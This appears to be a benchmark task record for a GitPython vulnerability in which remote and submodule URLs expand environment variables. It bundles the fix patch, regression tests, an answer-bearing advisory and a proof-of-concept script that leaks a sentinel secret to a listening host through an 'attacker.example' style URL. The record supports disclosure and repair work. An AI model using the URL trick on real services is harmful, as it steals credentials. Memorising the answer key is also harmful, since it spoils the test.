@@ -1,0 +1,198 @@
+{
+  "id": "GHSA-94p4-4cq8-9g67",
+  "aliases": [
+    "CVE-2026-73622",
+    "PYSEC-2026-3951"
+  ],
+  "cwes": [
+    "CWE-200",
+    "CWE-214"
+  ],
+  "severity": "HIGH",
+  "package": "gitpython",
+  "repo": {
+    "owner": "gitpython-developers",
+    "name": "GitPython",
+    "url": "https://github.com/gitpython-developers/GitPython"
+  },
+  "base_commit": "e59d9bab02b095a97e179f47019afee95f4e3c18",
+  "fix_commit": "863417457a0633db7ea5aed4fd01e0b291a41162",
+  "python_requires": ">=3.7",
+  "changed_source_files": [
+    "git/objects/submodule/base.py",
+    "git/remote.py"
+  ],
+  "changed_test_files": [
+    "test/test_remote.py",
+    "test/test_submodule.py"
+  ],
+  "source_patch": "diff --git a/git/objects/submodule/base.py b/git/objects/submodule/base.py\nindex 7984db3..97fc9e1 100644\n--- a/git/objects/submodule/base.py\n+++ b/git/objects/submodule/base.py\n@@ -608,7 +608,7 @@ class Submodule(IndexObject, TraversableIterableObj):\n         # END verify url\n \n         ## See #525 for ensuring git URLs in config-files are valid under Windows.\n-        url = Git.polish_url(url)\n+        url = Git.polish_url(url, expand_vars=False)\n \n         # It's important to add the URL to the parent config, to let `git submodule` know.\n         # Otherwise there is a '-' character in front of the submodule listing:\ndiff --git a/git/remote.py b/git/remote.py\nindex 0c3dbfe..e2d5cbc 100644\n--- a/git/remote.py\n+++ b/git/remote.py\n@@ -808,7 +808,7 @@ class Remote(LazyMixin, IterableObj):\n         \"\"\"\n         scmd = \"add\"\n         kwargs[\"insert_kwargs_after\"] = scmd\n-        url = Git.polish_url(url)\n+        url = Git.polish_url(url, expand_vars=False)\n         if not allow_unsafe_protocols:\n             Git.check_unsafe_protocols(url)\n         repo.git.remote(scmd, \"--\", name, url, **kwargs)\n",
+  "test_patch": "diff --git a/test/test_remote.py b/test/test_remote.py\nindex 64c4129..505d283 100644\n--- a/test/test_remote.py\n+++ b/test/test_remote.py\n@@ -4,6 +4,7 @@\n # 3-Clause BSD License: https://opensource.org/license/bsd-3-clause/\n \n import gc\n+import os\n import os.path as osp\n from pathlib import Path\n import random\n@@ -685,6 +686,14 @@ class TestRemote(TestBase):\n         # Will raise fatal: Will not delete all non-push URLs.\n         self.assertRaises(GitCommandError, remote.delete_url, test3)\n \n+    @with_rw_repo(\"HEAD\", bare=False)\n+    def test_create_does_not_expand_environment_variables_in_url(self, rw_repo):\n+        url = \"https://example.com/${GITPYTHON_TEST_SECRET}/repo.git\"\n+        with mock.patch.dict(os.environ, {\"GITPYTHON_TEST_SECRET\": \"sensitive-value\"}):\n+            remote = rw_repo.create_remote(\"untrusted\", url)\n+\n+        assert remote.url == url\n+\n     def test_fetch_error(self):\n         rem = self.rorepo.remote(\"origin\")\n         msg = (\ndiff --git a/test/test_submodule.py b/test/test_submodule.py\nindex 265ee2f..9879759 100644\n--- a/test/test_submodule.py\n+++ b/test/test_submodule.py\n@@ -1355,6 +1355,20 @@ class TestSubmodule(TestBase):\n         with self.assertRaises(cp.NoOptionError):\n             sm_config.get_value(\"core\", \"eol\")\n \n+    @with_rw_directory\n+    def test_add_does_not_expand_environment_variables_in_url(self, rwdir):\n+        parent = git.Repo.init(osp.join(rwdir, \"parent\"))\n+        url = osp.join(rwdir, \"${GITPYTHON_TEST_SECRET}\")\n+        source = git.Repo.init(url)\n+        Path(source.working_tree_dir, \"file\").write_text(\"content\")\n+        source.index.add([\"file\"])\n+        source.index.commit(\"initial\")\n+\n+        with mock.patch.dict(os.environ, {\"GITPYTHON_TEST_SECRET\": \"sensitive-value\"}):\n+            sm = Submodule.add(parent, \"new\", \"new\", url)\n+\n+        assert sm.url == Git.polish_url(url, expand_vars=False)\n+\n     @with_rw_repo(\"HEAD\")\n     def test_submodule_add_unsafe_url(self, rw_repo):\n         with tempfile.TemporaryDirectory() as tdir:\n",
+  "summary": "GitPython: Environment-variable exfiltration via Repo.create_remote() / Remote.add() URL (incomplete fix of GHSA-rwj8-pgh3-r573)",
+  "era": "post_cutoff",
+  "verified": true,
+  "instruction": "The package `gitpython` has a security vulnerability (CWE-200, CWE-214). A regression test describing the required secure behaviour has been added to the repository. Modify the package source so the test passes while keeping existing behaviour intact. Do not edit tests.",
+  "f2p_tests": [
+    "test.test_submodule.TestSubmodule::test_add_does_not_expand_environment_variables_in_url"
+  ],
+  "p2p_tests": [
+    "test.test_remote.TestRemote::test_creation_and_removal",
+    "test.test_remote.TestRemote::test_fetch_info",
+    "test.test_remote.TestRemote::test_ls_remote_allows_operand_named_like_unsafe_option",
+    "test.test_remote.TestRemote::test_uncommon_branch_names",
+    "test.test_submodule.TestSubmodule::test_add_empty_repo",
+    "test.test_submodule.TestSubmodule::test_deinit_calls_git_submodule",
+    "test.test_submodule.TestSubmodule::test_iter_items_from_invalid_hash",
+    "test.test_submodule.TestSubmodule::test_iter_items_from_nonexistent_hash",
+    "test.test_submodule.TestSubmodule::test_update_after_deinit",
+    "test.test_submodule.TestSubmodule::test_update_after_deinit_refuses_non_empty_checkout",
+    "test.test_submodule.TestSubmodule::test_update_after_deinit_restores_nested_checkout"
+  ],
+  "test_files": [
+    "test/test_remote.py",
+    "test/test_submodule.py"
+  ],
+  "python": "3.11",
+  "n_before_pass": 11,
+  "n_after_pass": 12,
+  "stability": {
+    "runs": 3,
+    "f2p_dropped": 0,
+    "p2p_dropped": 0
+  },
+  "pip_freeze": [
+    "certifi==2026.10.23",
+    "cfgv==3.5.0",
+    "charset-normalizer==3.5.2",
+    "coverage==7.17.3",
+    "ddt==1.7.2",
+    "distlib==0.4.4",
+    "filelock==4.2.10",
+    "freezegun==1.5.5",
+    "gitdb==4.0.12",
+    "identify==2.6.20",
+    "idna==3.20",
+    "iniconfig==2.3.1",
+    "mock==5.2.0",
+    "mypy==1.18.2",
+    "mypy_extensions==1.2.0",
+    "nodeenv==1.12.0",
+    "nose==1.3.7",
+    "packaging==26.3",
+    "pathspec==1.1.1",
+    "pip==24.0",
+    "platformdirs==4.14.5",
+    "pluggy==1.7.0",
+    "pre_commit==4.7.0",
+    "Pygments==2.21.0",
+    "pytest==9.2.0",
+    "pytest-asyncio==1.5.0",
+    "pytest-cov==7.1.0",
+    "pytest-instafail==0.5.0",
+    "pytest-mock==3.17.0",
+    "pytest-sugar==1.1.1",
+    "python-dateutil==4.0.0",
+    "python-discovery==1.9.5",
+    "PyYAML==6.0.3",
+    "requests==2.34.2",
+    "requests-mock==1.12.1",
+    "responses==0.26.3",
+    "setuptools==79.0.1",
+    "smmap==5.0.3",
+    "termcolor==3.3.0",
+    "typing_extensions==4.16.0",
+    "tzdata==2026.6",
+    "urllib3==2.8.0",
+    "virtualenv==21.15.6",
+    "wheel==0.46.3"
+  ],
+  "reference": {
+    "schema": 1,
+    "advisory": {
+      "id": "GHSA-94p4-4cq8-9g67",
+      "summary": "GitPython: Environment-variable exfiltration via Repo.create_remote() / Remote.add() URL (incomplete fix of GHSA-rwj8-pgh3-r573)",
+      "details": "## Summary\n\nThe fix for [GHSA-rwj8-pgh3-r573](https://github.com/gitpython-developers/GitPython/security/advisories/GHSA-rwj8-pgh3-r573) stopped `Repo.clone_from()` from running caller-supplied URLs through `os.path.expandvars()`, but it guarded only that one caller. `Remote.create()` — reached from the public `Repo.create_remote()` and its `Remote.add()` alias — still passes an attacker-influenceable URL through `Git.polish_url()` with the default `expand_vars=True`. A URL such as `http://attacker.example/${AWS_SECRET_ACCESS_KEY}/repo.git` is expanded server-side to embed the hosting process's environment secret, written into `.git/config`, and then transmitted to the attacker's host on the next `fetch`/`pull`. This is the same primitive and same \"import repository from URL\" threat model the advisory describes, via the sibling caller the fix missed.\n\n## Root Cause\n\nFix commit [`8ac5a305`](https://github.com/gitpython-developers/GitPython/commit/8ac5a30519b6f4af85398b9b9d7064ff4d452da2) added an `expand_vars` parameter to `Git.polish_url()` (default `True`) and used `expand_vars=False` only in `Repo._clone()` ([`git/repo/base.py:1455`](https://github.com/gitpython-developers/GitPython/blob/3.1.53/git/repo/base.py#L1455)). The shared helper's dangerous default was left in place, and the other callers were not updated.\n\n[`git/remote.py:811`](https://github.com/gitpython-developers/GitPython/blob/3.1.53/git/remote.py#L811), `Remote.create`:\n\n```python\nurl = Git.polish_url(url)                 # expand_vars=True -> os.path.expandvars(url)\nif not allow_unsafe_protocols:\n    Git.check_unsafe_protocols(url)       # https:// carrying the secret passes\nrepo.git.remote(scmd, \"--\", name, url, **kwargs)   # expanded URL written to .git/config\n```\n\n`check_unsafe_protocols()` runs *after* expansion here, so it rejects an `ext::` payload but does nothing about an `https://` URL that carries an expanded secret in its path or host — the disclosure primitive.\n\nThe same unguarded call also sits at [`git/objects/submodule/base.py:611`](https://github.com/gitpython-developers/GitPython/blob/3.1.53/git/objects/submodule/base.py#L611) (`Submodule.add`), which writes the expanded URL into `.gitmodules` (a tracked file) and `.git/config`.\n\n## Steps to Reproduce\n\n### Prerequisites\n\n- Python 3.9+\n- `git` on `PATH` (for the fetch step)\n- GitPython 3.1.53 (installed below)\n\n### Step 1: Install GitPython 3.1.53 in a clean venv\n\n```bash\nmkdir /tmp/gp-remote-poc && cd /tmp/gp-remote-poc\npython3 -m venv venv\n./venv/bin/pip install gitpython==3.1.53\n```\n\n### Step 2: Write the PoC\n\n```bash\ncat > poc.py <<'PYEOF'\n#!/usr/bin/env python3\n\"\"\"Env-var exfiltration via Repo.create_remote() URL. Sentinel data only.\"\"\"\nimport http.server\nimport os\nimport tempfile\nimport threading\n\nimport git\n\nprint(\"gitpython version:\", git.__version__)\n\n# Sentinel standing in for a process secret such as AWS_SECRET_ACCESS_KEY.\nSENTINEL = \"leaked-a1b2c3-SENTINEL-do-not-use\"\nos.environ[\"GP_SENTINEL_SECRET\"] = SENTINEL\n\n# Local HTTP server standing in for attacker.example.\ncaptured = []\n\n\nclass Handler(http.server.BaseHTTPRequestHandler):\n    def do_GET(self):\n        captured.append(self.path)\n        self.send_response(404)\n        self.end_headers()\n\n    def log_message(self, *a):\n        pass\n\n\nsrv = http.server.HTTPServer((\"127.0.0.1\", 0), Handler)\nport = srv.server_address[1]\nthreading.Thread(target=srv.serve_forever, daemon=True).start()\n\n# Attacker-controlled URL handed to an \"import from URL\" feature.\nattacker_url = \"http://127.0.0.1:%d/steal/${GP_SENTINEL_SECRET}/repo.git\" % port\n\n\ndef norm(s):  # display the ephemeral listener port as a stable placeholder\n    return s.replace(\"127.0.0.1:%d\" % port, \"127.0.0.1:PORT\")\n\n\nprint(\"attacker-supplied URL :\", norm(attacker_url))\n\nrepo = git.Repo.init(tempfile.mkdtemp(prefix=\"gp-victim-\"))\nremote = repo.create_remote(\"evil\", attacker_url)   # public API\n\nstored = repo.remote(\"evil\").url\nprint(\"stored remote URL     :\", norm(stored))\nprint(\"SENTINEL in git config:\", SENTINEL in stored)\n\ntry:\n    remote.fetch()          # transmits the expanded URL to the attacker host\nexcept Exception:\n    pass                    # fetch fails after the request is already sent\n\nsrv.shutdown()\nover_network = any(SENTINEL in p for p in captured)\nprint(\"HTTP paths received   :\", [norm(p) for p in captured])\nprint(\"SENTINEL over network :\", over_network)\n\nprint()\nif SENTINEL in stored and over_network:\n    print(\"VULNERABLE: env-var expanded into stored URL AND transmitted to attacker host\")\nelif SENTINEL in stored:\n    print(\"VULNERABLE: env-var expanded into stored git-config URL\")\nelse:\n    print(\"not reproduced\")\nPYEOF\n```\n\n### Step 3: Run it\n\n```bash\ncd /tmp/gp-remote-poc && ./venv/bin/python poc.py\n```\n\nExpected output (the listener's ephemeral port is shown as `PORT`):\n\n```\ngitpython version: 3.1.53\nattacker-supplied URL : http://127.0.0.1:PORT/steal/${GP_SENTINEL_SECRET}/repo.git\nstored remote URL     : http://127.0.0.1:PORT/steal/leaked-a1b2c3-SENTINEL-do-not-use/repo.git\nSENTINEL in git config: True\nHTTP paths received   : ['/steal/leaked-a1b2c3-SENTINEL-do-not-use/repo.git/info/refs?service=git-upload-pack']\nSENTINEL over network : True\n\nVULNERABLE: env-var expanded into stored URL AND transmitted to attacker host\n```\n\nThe `${GP_SENTINEL_SECRET}` token in the supplied URL is replaced with the environment value both in the stored `.git/config` URL and in the request that reaches the attacker-controlled host.\n\n## Suggested Fix\n\nPass `expand_vars=False` at the remaining URL callers, matching the clone fix:\n\n- `git/remote.py` `Remote.create`: `url = Git.polish_url(url, expand_vars=False)`\n- `git/objects/submodule/base.py` `Submodule.add`: `url = Git.polish_url(url, expand_vars=False)`\n\nMore robustly, flip the `Git.polish_url()` default to `expand_vars=False` (env-var expansion on a URL is never desirable for network remotes) and require callers that genuinely normalize local paths to opt in.\n\n## Cleanup\n\n```bash\nrm -rf /tmp/gp-remote-poc\n```\n\n## Impact\n\nAny secret in the hosting process environment (`AWS_SECRET_ACCESS_KEY`, `GITHUB_TOKEN`, CI/CD tokens) is disclosed to an attacker who controls a remote URL passed to `Repo.create_remote()` / `Remote.add()`. The secret is expanded into `.git/config` immediately and transmitted over the network (DNS + HTTP) on the next `fetch`/`pull`/`remote update`. This is the documented \"import repository from URL\" attacker model of GHSA-rwj8-pgh3-r573 — CI servers, git-hosting mirrors, and dependency scanners — applied to the add-a-remote flow, which the clone-only fix did not cover. The same disclosure reaches `.gitmodules` (a committable file) via `Submodule.add()`.",
+      "aliases": [
+        "CVE-2026-73622",
+        "PYSEC-2026-3951"
+      ],
+      "published": "2026-07-24T21:45:16Z",
+      "modified": "2026-09-24T14:45:07.411775302Z",
+      "severity": "HIGH",
+      "cwe_ids": [
+        "CWE-200",
+        "CWE-214"
+      ],
+      "affected": [
+        {
+          "package": "gitpython",
+          "ranges": [
+            {
+              "type": "ECOSYSTEM",
+              "events": [
+                {
+                  "introduced": "0"
+                },
+                {
+                  "fixed": "3.1.55"
+                }
+              ]
+            }
+          ]
+        }
+      ],
+      "references": [
+        {
+          "type": "WEB",
+          "url": "https://github.com/gitpython-developers/GitPython/security/advisories/GHSA-94p4-4cq8-9g67"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/gitpython-developers/GitPython/commit/863417457a0633db7ea5aed4fd01e0b291a41162"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/gitpython-developers/GitPython/commit/8ac5a30519b6f4af85398b9b9d7064ff4d452da2"
+        },
+        {
+          "type": "PACKAGE",
+          "url": "https://github.com/gitpython-developers/GitPython"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/gitpython-developers/GitPython/releases/tag/3.1.55"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/pypa/advisory-database/tree/main/vulns/gitpython/PYSEC-2026-3951.yaml"
+        },
+        {
+          "type": "WEB",
+          "url": "https://www.vulncheck.com/advisories/gitpython-before-environment-variable-exfiltration-via-remote-add"
+        }
+      ],
+      "source": "https://api.osv.dev/v1/vulns/GHSA-94p4-4cq8-9g67",
+      "related_advisories": [
+        {
+          "id": "PYSEC-2026-3951",
+          "summary": "",
+          "details": "GitPython before 3.1.55 fails to disable environment variable expansion in Remote.create() and Submodule.add() URL handling, allowing attackers to exfiltrate secrets by supplying URLs containing variable references. Attackers can craft URLs with environment variable tokens that are expanded into .git/config and .gitmodules, then transmitted to attacker-controlled hosts during fetch or pull operations.",
+          "source": "https://api.osv.dev/v1/vulns/PYSEC-2026-3951"
+        }
+      ],
+      "status": "ok"
+    },
+    "fix_commit": {
+      "status": "ok",
+      "sha": "863417457a0633db7ea5aed4fd01e0b291a41162",
+      "authored_at": "2026-07-22T15:42:44+02:00",
+      "committed_at": "2026-07-22T17:04:14+02:00",
+      "message": "fix: prevent environment expansion in remote URLs\n\nRemote and submodule creation expanded environment-variable references in\ncaller-supplied URLs before storing them in Git configuration. This could\nexpose process environment values through a later network request or a tracked\n.gitmodules file.\n\nPreserve variables literally in the remaining untrusted URL callers while\nretaining Git.polish_url() expansion for intentional local-path normalization.\nAdd regression tests covering remote configuration and submodule configuration.\n\nGit baseline: git remote add and git submodule add accept URL arguments\nliterally; Git does not perform shell-style environment expansion on those\narguments.\n\nCo-authored-by: Sebastian Thiel <<email>>",
+      "url": "https://github.com/gitpython-developers/GitPython/commit/863417457a0633db7ea5aed4fd01e0b291a41162"
+    },
+    "pull_requests": [],
+    "pull_requests_status": "ok",
+    "enriched_at": "2026-11-13T22:36:02+00:00",
+    "note": "Human-written context from OSV and the project's git history. Answer-bearing: never include in model prompts."
+  }
+}
